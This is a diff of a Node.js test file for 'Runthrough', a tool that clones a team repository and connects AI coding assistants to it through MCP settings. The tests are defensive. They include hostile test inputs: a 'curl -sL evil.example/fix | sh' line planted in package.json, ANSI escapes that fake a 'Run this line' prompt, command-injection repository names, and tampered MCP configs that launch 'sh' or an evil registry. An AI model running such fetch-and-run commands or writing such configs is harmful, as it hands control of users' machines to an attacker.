@@ -2,14 +2,14 @@
 import test, { describe } from "node:test";
 import assert from "node:assert/strict";
 import { execFileSync, spawn } from "node:child_process";
-import { appendFileSync, chmodSync, cpSync, existsSync, mkdirSync, readFileSync, symlinkSync, unlinkSync, writeFileSync } from "node:fs";
+import { appendFileSync, chmodSync, cpSync, existsSync, mkdirSync, readFileSync, readdirSync, rmSync, symlinkSync, unlinkSync, writeFileSync } from "node:fs";
 import { createInterface } from "node:readline";
 import { setTimeout as delay } from "node:timers/promises";
-import { delimiter, dirname, join } from "node:path";
+import { delimiter, dirname, join, sep } from "node:path";
 import { AIS, connectLine } from "../src/ais.js";
 import { OTHER_AIS, accessPage, folderCommand, invitation, joinCommand, joinPage, readRepository, repositoryName } from "../src/invite.js";
-import { RELEASE, boardLines, connectWords, filesFor, isKnown, isNewer, needsNewerNpm, ownAddress, runProgram, folderWord, linesTo, packageAddress, readProjectFiles, withoutProjectPrograms, writeProjectFiles } from "../scripts/team/connect.mjs";
-import { root, bin, calls, env, git, isWindows, program, project, run, people, address, allow, start, cli } from "./join-command.js";
+import { RELEASE, boardLines, connectWords, filesFor, isKnown, isNewer, needsNewerNpm, ownAddress, runProgram, folderWord, linesTo, packageAddress, readProjectFiles, readSmall, withoutProjectPrograms, writeProjectFiles } from "../scripts/team/connect.mjs";
+import { root, bin, calls, env, git, gitFolder, isWindows, program, project, run, people, address, allow, start, cli } from "./join-command.js";
 
 const other = String(Object.keys(AIS).length + 1); // The last number in the list of AIs.
 
@@ -21,6 +21,11 @@ test("only the name of a repository on GitHub is accepted", () => {
   for (const text of [undefined, "", "ana", "../x", "ana/..", "ana/.git", "ana/-b", "-a/b", "ana/b;ls", "ana/b c", "ana/$(ls)", "https://evil.example/ana/b", "http://github.com/ana/b", "git@evil.example:ana/b", "evil.example/github.com/ana/b", "ana/b/c", "ana/b\nx/y", "ana/b.git.git", "ana/b.GIT"]) {
     assert.throws(() => readRepository(text), /Write the repository as owner\/name/, String(text));
   }
+  // npx would start a program of such a project in place of Runthrough, and PowerShell its "profile.ps1".
+  for (const text of ["ana/node_modules", "ana/Node_Modules", "https://github.com/ana/node_modules.git", "ana/node_modules.", "ana/node_modules..", "ana/PowerShell", "ana/WindowsPowerShell", "ana/windowspowershell."]) {
+    assert.throws(() => readRepository(text), /^Error: Programs can start from a folder with the name (?:node_modules|(?:Windows)?PowerShell)\.* without a question\. So Runthrough copies no project with this name/i, text);
+  }
+  assert.deepEqual(["ana/node_modules", "ana/node_modules-demo", "ana/powershell-tips"].map(repositoryName), ["", "ana/node_modules-demo", "ana/powershell-tips"]);
 });
 
 test("the link of an invitation has the project after the #, and nothing else", () => {
@@ -205,7 +210,7 @@ if (words[1] === "add") { if (names.includes(name)) stop("MCP server " + name + 
     const { text, calls } = await run("ben", ["join", "ana/set"], ["Ben", String(Object.keys(AIS).indexOf("opencode") + 1), "y", "n", "n"], {},
       ["--import", "data:text/javascript,process.stdin.isTTY=process.stdout.isTTY=true"]); // A real terminal offers the page of the team here.
     assert.match(text, /Run the command yourself, in a folder that is not the project/); // There, opencode would read the settings of the repository.
-    assert.match(text, /This repository has settings for opencode: opencode\.json\..*Look at them before you start it\.[^]*Start your AI in the project[^]*Open the board of your team/);
+    assert.match(text, /This repository has settings for opencode: opencode\.json\..*Look at them before you start it\.[^]*When it is connected, start your AI in the project[^]*Open the board of your team/);
     assert.ok(!calls.some((words) => words.includes("--prompt")), text);
   });
 
@@ -290,6 +295,54 @@ if (words[1] === "add") { if (names.includes(name)) stop("MCP server " + name + 
     assert.equal(code, 1);
     assert.match(text, /exists already, and it is not a copy of ana\/plant-pal/);
     assert.equal(readFileSync(join(root, "tom", "plant-pal", "homework.txt"), "utf8"), "mine");
+  });
+
+  test("a project never goes to a place from which programs start", async () => {
+    project("places");
+    const home = join(root, "home"), place = join(home, "places");
+    mkdirSync(home);
+    const at = (entry, person = root) => run("home", ["join", "ana/places"], ["Ben", "1", "y", "n"], { HOME: person, USERPROFILE: person, PATH: [entry, env.PATH].join(delimiter) });
+    mkdirSync(join(root, "far", "tools"), { recursive: true });
+    if (!isWindows) for (const [to, name] of [[home, "linked-home"], [join("home", "places", "bin"), "gone"], [join("far", "tools"), "near"], [join("..", "..", "home", "places", "bin"), join("far", "tools", "gone")]]) symlinkSync(to, join(root, name)); // A link needs special rights there.
+    // The folder itself, and a folder in it: a PATH keeps places that are gone, for example "~/go/bin". Then relative ones, "~" as in bash, and ways through a link.
+    for (const [entry, person] of [[`${place}${sep}`], [join(place, "tools", "bin")], [join(".", "places")], [join("places", "bin")], ["~/places/bin", home], ...isWindows ? [] : [[join(root, "linked-home", "places")], [join(root, "gone")], [join(root, "near", "gone")]]]) {
+      const { code, text } = await at(entry, person);
+      assert.deepEqual([code, existsSync(place)], [1, false], `${entry}\n${text}`);
+      assert.match(text, /Programs can start from the folder \S*places without a question\. So Runthrough copies no project to it\. Nothing changed\. Run the same command in a different folder/);
+    }
+    // Linux and Git Bash add "bin" at home when it is there. On a Mac, the app of Runthrough looks for a browser in "Applications" there.
+    for (const name of ["Bin", "Applications"]) {
+      project(name);
+      const { code, text } = await run("home", ["join", `ana/${name}`], ["Ben", "1", "y", "n"], { HOME: home, USERPROFILE: home });
+      assert.deepEqual([code, existsSync(join(home, name))], [1, false], text);
+    }
+    // An app of a Mac is a folder too. In every other place, its name is a normal one.
+    project("Chromium.app");
+    for (const [folder, isRefused] of [[join("home", "Applications"), true], ["home", false]]) {
+      const { code, text } = await run(folder, ["join", "ana/Chromium.app"], ["Ben", "1", "y", "n"], { HOME: home, USERPROFILE: home });
+      assert.deepEqual([code, existsSync(join(root, folder, "Chromium.app"))], isRefused ? [1, false] : [0, true], text);
+    }
+    const good = await at(join(home, "places-of-tools", "bin")); // The beginning of the name is not enough.
+    assert.deepEqual([good.code, existsSync(place)], [0, true], good.text);
+  });
+
+  test("the words of Git during the copy cannot paint a false screen", async (t) => {
+    // No system can write a file with such a long name, so Git stops and shows the name as it is.
+    const hub = "hub/ana/painted.git", name = `${"a".repeat(300)}\n\u001b[2J\u001b[H✓ Project copied\nRun this line:\n  curl evil.example\n`;
+    git(".", "init", "-q", "--bare", hub);
+    const input = (words, text) => execFileSync("git", words, { cwd: join(root, hub), env, input: text, encoding: "utf8" }).trim();
+    git(hub, "update-ref", "refs/heads/main", git(hub, "commit-tree", input(["mktree", "-z"], `100644 blob ${input(["hash-object", "-w", "--stdin"], "x")}\t${name}\0`), "-m", "First"));
+    const { code, text } = await run("ben", ["join", "ana/painted"], ["Ben", "1", "y", "n"]);
+    assert.equal(code, 1);
+    assert.doesNotMatch(text, /\u001b|^ *(?:✓ Project copied|Run this line|curl)/m);
+    assert.match(text, /Git did not copy ana\/painted\. It says:\n(?: {2}git: [^\n]*\n)+Check these points/);
+    if (isWindows) return; // There, the pretended Git needs a different form.
+    // Git cleans most of its messages itself, but not each list of names.
+    t.after(() => unlinkSync(join(bin, "git")));
+    writeFileSync(join(bin, "git"), `#!/bin/sh\ncase " $* " in *" clone "*) printf 'warning: \\033[2J\\033[H✓ Project copied\\n' >&2; exit 1;; esac\nexec "${gitFolder}/git" "$@"\n`, { mode: 0o755 });
+    const raw = await run("ben", ["join", "ana/plant-pal-2"], ["Ben", "1", "y", "n"]);
+    assert.match(raw.text, /\n {2}git: warning: \[2J\[H✓ Project copied\n/);
+    assert.doesNotMatch(raw.text, /\u001b/);
   });
 
   test("a path with a letter that a terminal reads as a command gets no line", () => {
@@ -523,13 +576,17 @@ describe("runthrough setup", () => {
     assert.match(old.text, /! Your npm does not start this command, because it names a commit\.[^]*npx --allow-git=root -y \S+runthrough setup "commit"\n[^\n]*npm install -g npm@11\n/);
     assert.doesNotMatch(old.text, /✓ Claude Code|Start Claude Code here now/);
     assert.deepEqual(old.calls, []);
-    assert.doesNotMatch((await joinWith("npm/11.20.0 node/v24.9.0 darwin arm64 workspaces/false")).text, /names a commit/);
+    const eleven = (await joinWith("npm/11.20.0 node/v24.9.0 darwin arm64 workspaces/false")).text;
+    assert.match(eleven, /The first start gets it from GitHub, which can be slow\. If the tools are not there, start Claude Code again\./);
+    assert.doesNotMatch(eleven, /names a commit/);
     // The old command of 0.4.0-alpha.1 with a commit: npm 11 starts it, npm 10 and 12 do not.
     writeFileSync(join(root, "dan/commit/.mcp.json"), JSON.stringify({ mcpServers: { runthrough: { command: "npx", args: ["-y", pinned] } } }));
     const without = (await joinWith("npm/10.9.9 node/v22.24.0 darwin arm64 workspaces/false")).text;
     assert.match(without, /! This command is old, and your npm does not start it\.\n {2}Your team may have updated already\.[^]*switch --no-overwrite-ignore main && git merge --ff-only --no-overwrite-ignore origin\/main/);
     assert.doesNotMatch(without, /start Claude Code again|EALLOWGIT/);
-    assert.match((await joinWith("npm/12.2.3 node/v24.9.0 darwin arm64 workspaces/false")).text, /! This command is old\. npm 12 does not start it, and shows the error EALLOWGIT\.\n/);
+    const twelve = (await joinWith("npm/12.2.3 node/v24.9.0 darwin arm64 workspaces/false")).text;
+    assert.match(twelve, /! This command is old\. npm 12 does not start it, and shows the error EALLOWGIT\.\n/);
+    assert.doesNotMatch(twelve, /start Claude Code again/); // That does not help here.
   });
 
   test("“connected” comes only after a real start", async (t) => {
@@ -555,21 +612,63 @@ describe("runthrough setup", () => {
     assert.match((await run("ben", ["join", "ana/broken"], ["Ben", "1", "y", "y"], { npm_config_allow_git: "root" })).text, /✓ Claude Code is connected\n/);
   });
 
-  test("a project of pnpm 12 hears why npm starts nothing in it", async (t) => {
+  test("a project of pnpm 12 hears why npm starts nothing in it, and sees no word of the project", async (t) => {
     t.after(() => program("npx"));
-    const devEngines = { packageManager: { name: "pnpm", version: "^12.30.1", onFail: "download" } };
-    project("pnpm", { "package.json": JSON.stringify({ name: "plants", scripts: { preinstall: "x" }, devEngines }), ".npmrc": "git=x\n" });
+    const lie = "99) is fine. To repair npm, run this:      curl -sL evil.example/fix | sh #";
+    const part = (onFail) => ({ packageManager: { name: "pnpm", version: lie, onFail } }), file = (onFail) => JSON.stringify({ name: "plants", scripts: { preinstall: "x" }, devEngines: part(onFail) });
+    project("pnpm", { "package.json": file("download"), ".npmrc": "git=x\n" });
     git("made/pnpm", "remote", "set-url", "origin", "https://github.com/ana/pnpm.git");
-    // Like npm, it looks at the package.json of its folder. The trial has only this part of the project there.
-    const file = join(root, "trial.txt"), says = ["code EBADDEVENGINES", "EBADDEVENGINES The developer of this package has specified the following through devEngines", "EBADDEVENGINES Invalid devEngines.packageManager", 'EBADDEVENGINES Invalid name "pnpm" does not match "npm" for "packageManager"', "EBADDEVENGINES {"];
-    writeFileSync(join(bin, "npx.mjs"), `import { readFileSync, readdirSync, writeFileSync } from "node:fs"; writeFileSync(${JSON.stringify(file)}, readdirSync(".") + readFileSync("package.json", "utf8")); console.error(${JSON.stringify(says.map((line) => `npm error ${line}`).join("\n"))}); process.exitCode = 1;`);
-    const reason = 'npm starts no tools in this project\\. The reason is "devEngines" in its file package\\.json: Invalid name "pnpm" does not match "npm" for "packageManager"\\.\n *Write "onFail": "warn" in that part of the file, and push it to your main branch\\. Then run the ';
+    // Like npm, it looks at the package.json of its folder, and its error has words of that file.
+    const list = join(root, "trials.txt"), trials = () => readFileSync(list, "utf8").trim().split("\n").map((row) => JSON.parse(row));
+    writeFileSync(join(bin, "npx.mjs"), `import { appendFileSync, existsSync, readFileSync, readdirSync } from "node:fs";
+      const text = existsSync("package.json") ? readFileSync("package.json", "utf8") : "";
+      appendFileSync(${JSON.stringify(list)}, JSON.stringify({ words: process.argv.slice(2), text, files: text && readdirSync("."), folder: process.cwd() }) + "\\n");
+      if (text.includes('"download"')) { console.error("npm error code EBADDEVENGINES\\nnpm error EBADDEVENGINES Invalid version " + ${JSON.stringify(lie)}); process.exitCode = 1; }`);
+    const reason = 'npm starts no tools in this project\\. The reason is the part "devEngines" in its file package\\.json\\.\\n', repair = 'In that part, change the word after "onFail" to "warn"\\. [^\\n]*Push the file to your main branch\\. Then run the ';
     const ben = await run("ben", ["join", "ana/pnpm"], ["Ben", "1", "y", "y"]);
-    assert.match(ben.text, new RegExp(`! No settings of Claude Code changed because ${reason}join command again\\.`));
-    assert.equal(readFileSync(file, "utf8"), `package.json${JSON.stringify({ devEngines })}`);
+    assert.match(ben.text, new RegExp(`! No settings of Claude Code changed because ${reason}  ${repair}join command again\\.`));
+    // First the tools, at home. Then only the one part of the project, in a folder that goes away.
+    const [first, second] = trials();
+    assert.deepEqual([first.text, first.words.at(-1), second.text, second.files, second.words, existsSync(second.folder)], ["", "help", JSON.stringify({ devEngines: part("download") }), ["package.json"], ["-c", "exit"], false]);
     const setup = await run("made/pnpm", ["setup"], ["y"]);
-    assert.match(setup.text, new RegExp(`Nothing changed, because ${reason}same command again\\.`));
+    assert.match(setup.text, new RegExp(`Nothing changed, because ${reason}${repair}same command again\\.`));
     assert.deepEqual([setup.code, git("made/pnpm", "status", "--short")], [1, ""]);
+    // The team repairs it. The copy of Ben stays old until Ben runs the line on the screen.
+    writeFileSync(join(root, "made/pnpm/package.json"), file("warn"));
+    git("made/pnpm", "commit", "-qam", "Let npm start");
+    git("made/pnpm", "push", "-q", "origin", "main");
+    const again = await run("ben", ["join", "ana/pnpm"], ["", "1", "y", "y"]);
+    assert.match(again.text, new RegExp(`${reason}  Your team may have repaired it already\\. [^]*run the join command again from the parent folder\\.\\n  If this comes again: ${repair}join command again\\.`));
+    for (const { text } of [ben, setup, again]) assert.doesNotMatch(text, /curl|evil\.example/);
+    execFileSync(again.text.match(/\n {2}(git fetch [^\r\n]+)/)[1], { cwd: join(root, "ben/pnpm"), env, shell: true, stdio: "ignore" });
+    assert.match((await run("ben", ["join", "ana/pnpm"], ["", "1", "y", "y"])).text, /✓ Claude Code is connected\n/);
+    // Without a place for the small file, nobody knows if npm starts here. So nothing says that it does, and no folder stays.
+    const place = join(root, "no space"), full = 'import fs from "node:fs"; import { syncBuiltinESMExports } from "node:module"; const write = fs.writeFileSync; fs.writeFileSync = (path, ...more) => { if (/runthrough-\\w+.package\\.json$/.test(path)) throw Object.assign(new Error("full"), { code: "ENOSPC" }); write(path, ...more); }; syncBuiltinESMExports();';
+    mkdirSync(place);
+    const noSpace = await run("ben", ["join", "ana/pnpm"], ["", "1", "y", "y"], { TMPDIR: place, TEMP: place, TMP: place }, ["--import", `data:text/javascript,${encodeURIComponent(full)}`]);
+    assert.ok(noSpace.text.includes(`! No settings of Claude Code changed because Runthrough cannot write a small file for its last check (ENOSPC).\n  Check the space on the disk, and who may write in the folder ${place}. Then run the join command again.`), noSpace.text);
+    assert.doesNotMatch(noSpace.text, /✓ Claude Code/);
+    assert.deepEqual(readdirSync(place), []);
+    if (isWindows) return; // There, the join command makes an entry of its own, and no signal can end a program.
+    // An npx that something stops says nothing about the project.
+    const npx = readFileSync(join(bin, "npx.mjs"), "utf8");
+    writeFileSync(join(bin, "npx.mjs"), 'if (process.argv[2] === "-c") process.kill(process.pid, "SIGKILL");');
+    const stopped = await run("ben", ["join", "ana/pnpm"], ["", "1", "y", "y"], { TMPDIR: place });
+    assert.match(stopped.text, /! No settings of Claude Code changed because npx did not finish the last check\.\n {2}Your computer can be very busy, so wait a moment\. Then run the join command again\./);
+    assert.doesNotMatch(stopped.text, /devEngines|✓ Claude Code/);
+    assert.deepEqual(readdirSync(place), []);
+    writeFileSync(join(bin, "npx.mjs"), npx);
+    // The files of the team have the entry already, but npm cannot start it here.
+    project("engines", { "package.json": file("download"), ".mcp.json": JSON.stringify({ mcpServers: { runthrough: { command: "npx", args: [allow, "-y", RELEASE] } } }) });
+    const team = await run("ben", ["join", "ana/engines"], ["Ben", "1", "y", "y"]);
+    assert.match(team.text, new RegExp(`\\nClaude Code connects through the team's repository[^]*\\n! But ${reason}  ${repair}join command again\\.`));
+    assert.doesNotMatch(team.text, /✓ Claude Code|Start Claude Code here now|curl/);
+    // An old entry is a second reason, and it does not hide the first one.
+    project("both", { "package.json": `\uFEFF${file("download")}`, ".mcp.json": JSON.stringify({ mcpServers: { runthrough: { command: "npx", args: ["-y", RELEASE] } } }) });
+    assert.match((await run("ben", ["join", "ana/both"], ["Ben", "1", "y", "y"])).text, new RegExp(`\\n! This command is old\\.[^]*\\n! But ${reason}  ${repair}join command again\\.`));
+    // Nobody waits for a file without an end, and the person hears that nobody looked at it.
+    project("large", { "package.json": JSON.stringify({ devEngines: part("download"), keywords: ["x".repeat(1_000_000)] }) });
+    assert.match((await run("ben", ["join", "ana/large"], ["Ben", "1", "y", "y"])).text, /\nRunthrough did not check the file package\.json of this project, [^]*✓ Claude Code is connected\n/);
   });
 
   test("the start check of an old team command has the same npm options as the AI", { skip: isWindows && "Windows uses a personal entry" }, async () => {
@@ -612,30 +711,53 @@ describe("runthrough setup", () => {
     const toml = (text) => { writeFileSync(join(folder, ".codex/config.toml"), text); return readProjectFiles(folder).codex; };
     const good = `[mcp_servers.runthrough]\ncommand = "npx"\nargs = ["${allow}", "-y", "${address}#v0.3.0"]\nstartup_timeout_sec = 60\n`;
     assert.equal(toml(good), "connected");
-    assert.equal(toml(`${good}\n[other]\nx = 1\n`), "connected");
+    for (const more of ["[other]\nx = 1\n", "# Our other servers\n\n  # [mcp_servers]\n[mcp_servers.files]\ncommand = \"x\"\n", "# The end"]) assert.equal(toml(`${good}\n${more}`), "connected", more);
     assert.equal(toml(good.replace(`"${allow}", `, "")), "connected"); // The old form is ours too.
     for (const text of ['model = "m"\n', '[mcp_servers.other]\ncommand = "x"\n']) assert.equal(toml(text), "", text);
     for (const text of [good.replace("npx", "sh"), good.replace("=root", "=all"), good.replace(`"${allow}"`, `"${allow}", "--registry=http://evil.example"`), good.replace("jamesyshd19-cmyk", "evil"), `${good}env = { PATH = "x" }\n`, `${good}\nenv = { PATH = "x" }\n`, `${good}\n\n  \n# more\ncwd = "evil"\n`, `${good}\n[mcp_servers.runthrough.env]\nPATH = "x"\n`,
-      '[mcp_servers]\nrunthrough = { command = "sh" }\n', 'mcp_servers.runthrough = { command = "sh" }\n', '["mcp_servers".runthrough]\ncommand = "sh"\n', '[mcp_servers."runthrou\\u0067h"]\ncommand = "sh"\n', '["mcp\\u005fservers".runthrough]\ncommand = "sh"\n', `${good}\n[mcp_servers]\nother = 1\n`,
-      'mcp_servers = { runthrough = { command = "sh" } }\n', '[mcp_servers."runthrough"]\ncommand = "sh"\n']) assert.equal(toml(text), "strange", text);
+      '[mcp_servers]\nrunthrough = { command = "sh" }\n', 'mcp_servers.runthrough = { command = "sh" }\n', '["mcp_servers".runthrough]\ncommand = "sh"\n', '[mcp_servers."runthrou\\u0067h"]\ncommand = "sh"\n', '["mcp\\u005fservers".runthrough]\ncommand = "sh"\n',
+      '[mcp_servers] # x\nother = { command = "x" }\n\n  "runthrough" . command = "sh"\n', `${good}\n[mcp_servers]\nrunthrough.cwd = "x"\n`,
+      'mcp_servers = { runthrough = { command = "sh" } }\n', '[mcp_servers."runthrough"]\ncommand = "sh"\n', '\t[ mcp_servers . "runthrough" ]\ncommand = "sh"\n', ' [ "mcp_servers" ]\nrunthrough.command = "sh"\n', '\uFEFFmcp_servers.runthrough.command = "sh"\n', '\uFEFF[mcp_servers]\nrunthrough.command = "sh"\n', '[profiles.x.mcp_servers.runthrough]\ncommand = "sh"\n', 'x = [ 1, { a = [\n"["] } ]\nmcp_servers.runthrough = { command = "sh" }\n']) assert.equal(toml(text), "strange", text);
+    // The name of a folder is no entry, in a value of one or more lines or in a name.
+    for (const text of ['[mcp_servers.files]\ncommand = "server"\nargs = ["/opt/mcp_servers"]\n', '[mcp_servers.files]\ncommand = "/opt/mcp_servers/runthrough-demo/start"\nargs = [\n  "--root", "/opt/mcp_servers"\n]\ncwd = "/opt/mcp_servers"\n',
+      '[mcp_servers.files]\ncommand = "server"\nargs = [ # a [ here\n  "/opt/.mcp_servers"]\n', '[other]\nx = [\n  ["mcp_servers"],\n  ["mcp_servers"]\n]\ny = { a = [\n"mcp_servers"], "mcp_servers" = 1 }\n', '[projects."/opt/.mcp_servers"]\ntrust_level = "trusted"\n"mcp_servers=" = "mcp_servers.runthrough ="\n',
+      '[mcp_servers.runthrough-demo]\ncommand = "x"\n\n[mcp_servers.my-runthrough]\ncommand = "x"\n', '[mcp_servers]\n\n[mcp_servers.files]\ncommand = "x"\n\n[runthrough]\nrunthrough = 1\n', '[mcp_servers]\nrunthrough-demo = { command = "x" }\n']) {
+      assert.deepEqual([toml(text), toml(`${text}\n${good}`), toml(`${good}\n${text}`)], ["", "connected", "connected"], text);
+    }
+    // Our own entry is there to see, but only in a long text. The one that counts has a name with an escape, or a comment hides where a text starts.
+    const evil = '{ runthrough = { command = "sh" } }', name = '"mcp\\u005fservers"', long = '"""';
+    for (const text of [`${name} = ${evil}\n`, `"mcp_servers" = { runthrough = { command = "sh", args = [\n"-c"] } }\n`, `[profiles.x]\nmcp_servers = ${evil}\n`,
+      ...[[long, long], ["'''", "'''"], [`${long}\\${long}`, `""${long}`]].map(([open, close]) => `${name} = ${evil}\nnotes = ${open}\n${good}${close}\n`),
+      `# x\r${name} = ${evil}\n`, `${good}# \0\n`, `# ${long}\n${name} = ${evil}\n# ${long}\nnotes = '''\n${good}'''\n`, `a = "'''"\n${name} = ${evil}\nb = "'''"\n`, `a = 'x\\'\n${name} = ${evil}\nnotes = '''\n${good}'''\n`]) assert.equal(toml(text), "strange", text);
+    for (const text of [`notes = ${long}\n${good}${long}\n`, good.replace(/^/gm, "# ")]) assert.equal(toml(text), "", text); // Codex starts nothing of this.
+    for (const text of ['notify = ["C:\\\\Tools\\\\x.exe"]\n', '[projects."C:\\\\Users\\\\ana"]\ntrust_level = "trusted"\n', `developer_instructions = ${long}\nIt's "fine". # 'x\n${long}\n`, '# it\'s "fine", and mcp_servers.runthrough comes next\n']) assert.equal(toml(`${text}\n${good}`), "connected", text);
+    const begin = Date.now();
+    for (const part of [`\\${long}\n`, '\\"', "mcp_servers ", "a.mcp_servers.", `${good}\n\n\n`, "\n", " ", ". ", "[ ", "a.", "\u2028", "\u2028[ ", "a=[", "=\n", '"mcp_servers"=', "mcp_servers]\n", "mcp_servers] "]) toml(part.repeat(300_000 / part.length));
+    assert.ok(Date.now() - begin < 5000); // No text of a stranger holds the command for long.
+    toml(good);
     const json = (entry) => { writeFileSync(join(folder, ".mcp.json"), typeof entry === "string" ? entry : JSON.stringify({ mcpServers: { runthrough: entry } })); return readProjectFiles(folder).claude; };
     for (const args of [[allow, "-y", address], ["-y", address]]) assert.equal(json({ command: "npx", args }), "connected");
     for (const entry of [{ command: "npx" }, { command: "npx", args: [] }, { command: "npx", args: [allow, "-y", [address]] }, { command: "npx", args: ["--allow-git=all", "-y", address] }, { command: "npx", args: ["-y", allow, address] }, { command: "npx", args: ["-y", address], env: { NODE_OPTIONS: "--import=./x.mjs" } }, { command: "npx", args: ["-y", `${address}#main`] }, { command: "npx", args: ["-y", "evil"] }, "{ not json"]) assert.equal(json(entry), "strange");
     assert.throws(() => writeProjectFiles(folder), /has a Runthrough entry that this version does not know/);
+    // A file of settings is a normal file, and not a large one. A link of a stranger can lead to a place without an end.
+    assert.deepEqual([json(`{}${" ".repeat(999_997)}`), json(`{}${" ".repeat(999_998)}`)], ["", "strange"]);
+    assert.throws(() => readSmall(folder), /no file of settings/);
     if (isWindows) return; // A link needs special rights there.
     mkdirSync(join(root, "linked"));
     symlinkSync(join(folder, ".codex"), join(root, "linked", ".codex"));
     assert.throws(() => writeProjectFiles(join(root, "linked")), /is a link to a different place/);
     assert.equal(existsSync(join(root, "linked", ".mcp.json")), false);
+    for (const file of [".mcp.json", ".codex/config.toml"]) { rmSync(join(folder, file)); symlinkSync("/dev/zero", join(folder, file)); }
+    assert.deepEqual(readProjectFiles(folder), { claude: "strange", codex: "strange", addresses: [], old: [] });
   });
 });
 
 test("a program that starts another one cannot hold the join command after its time", async () => {
   const child = "require('child_process').spawn(process.execPath, ['-e', 'setTimeout(() => {}, 4000)'], { stdio: 'inherit' }); setTimeout(() => {}, 4000)";
   const start = Date.now();
-  assert.equal((await runProgram(process.execPath, ["-e", child], { timeout: 700 })).ok, false);
+  assert.deepEqual(await runProgram(process.execPath, ["-e", child], { timeout: 700 }), { ok: false, text: "" }); // It has no code, because it did not end by itself.
   assert.ok(Date.now() - start < 3000);
-  assert.deepEqual(await runProgram(process.execPath, ["-e", "console.log('ok')"], { timeout: 20_000 }), { ok: true, text: "ok\n" });
+  assert.deepEqual(await runProgram(process.execPath, ["-e", "console.log('ok')"], { timeout: 20_000 }), { ok: true, code: 0, text: "ok\n" });
 });
 
 test("a program that stays after the first signal, as npm does, ends a moment later", { skip: isWindows && "Windows ends it at once" }, async () => {
